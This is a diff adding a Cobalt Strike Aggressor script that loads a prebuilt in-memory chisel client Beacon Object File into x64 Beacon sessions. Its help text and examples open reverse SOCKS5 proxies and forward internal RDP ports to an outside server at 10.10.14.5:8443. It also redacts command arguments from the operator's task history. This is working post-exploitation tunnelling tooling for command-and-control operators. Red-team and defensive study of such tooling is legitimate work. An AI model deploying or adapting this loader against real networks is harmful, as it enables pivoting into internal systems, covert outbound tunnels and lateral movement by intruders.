@@ -1,0 +1,66 @@
+# chisel-BOF — Cobalt Strike Aggressor Script loader (x64 Beacon)
+#
+# UNTESTED on a live Cobalt Strike teamserver. Included so Cobalt Strike operators
+# can try the same prebuilt .o without compiling it themselves. Verified target:
+# Maelstrom CoffeeLdr (see README.md for details and known caveats).
+#
+# Load: Cobalt Strike -> Script Manager -> Load -> chisel-bof.cna
+# Object file expected at ObjectFiles/chisel-bof.coffee.x64.o relative to this .cna.
+
+beacon_command_register(
+    "chisel-bof",
+    "In-memory chisel v3 client BOF (SOCKS5 / reverse TCP forwards, x64)",
+    "INFO:\n" .
+    "Run chisel client in memory as a COFF BOF. Requires chisel server with TLS\n" .
+    "(--tls-cert ... --tls-key ... --reverse; self-signed certificate is OK).\n" .
+    "x64 Beacon only. Use a dedicated Beacon session for long-lived tunnels.\n" .
+    "Pass --max-retry-count N so go() can return after server shutdown.\n\n" .
+    "USAGE:\n" .
+    "chisel-bof <url> <remotes and flags>\n" .
+    "chisel-bof help\n\n" .
+    "EXAMPLES:\n" .
+    "chisel-bof https://10.10.14.5:8443 R:127.0.0.1:1080:socks --max-retry-count 5\n" .
+    "chisel-bof https://10.10.14.5:8443 R:127.0.0.1:13389:internal-host:3389 --max-retry-count 5\n"
+);
+
+sub _chb_load_bof {
+    local('$handle $data');
+    $handle = openf(script_resource("ObjectFiles/chisel-bof.coffee.x64.o"));
+    $data = readb($handle, -1);
+    closef($handle);
+    return $data;
+}
+
+alias chisel-bof {
+    local('$barch $data $cmdline $args');
+    $barch = barch($1);
+    $cmdline = substr($0, 11);
+
+    if ($cmdline eq "" || $cmdline eq "help") {
+        println("chisel-BOF (x64): in-memory chisel v3 client (COFF BOF)");
+        println("  chisel-bof https://SERVER:PORT R:127.0.0.1:1080:socks --max-retry-count 5");
+        println("  Chisel server must speak TLS: chisel server --reverse --tls-cert c.pem --tls-key k.pem -p 8443");
+        println("  Clean stop: close chisel server with --max-retry-count N set -> go() returns.");
+        println("  Status: UNTESTED on live Cobalt Strike (verified on Maelstrom CoffeeLdr).");
+        return;
+    }
+
+    if (!($barch eq "x64")) {
+        berror($1, "chisel-BOF is x64 only (Beacon arch: " . $barch . ")");
+        return;
+    }
+
+    $data = _chb_load_bof();
+    if (strlen($data) == 0) {
+        berror($1, "could not read ObjectFiles/chisel-bof.coffee.x64.o next to chisel-bof.cna");
+        return;
+    }
+
+    # Single zero-terminated string record (z). chisel-BOF pe_args(pe_tokenize) unpacks
+    # both CS bof_pack layout and header-prefixed Packer layouts, then splits on spaces/quotes.
+    $args = bof_pack($1, "z", $cmdline);
+
+    # Generic label: never log cleartext --auth credentials in CS task history.
+    btask($1, "Running chisel-BOF in-memory chisel client (command args redacted)");
+    beacon_inline_execute($1, $data, "go", $args);
+}
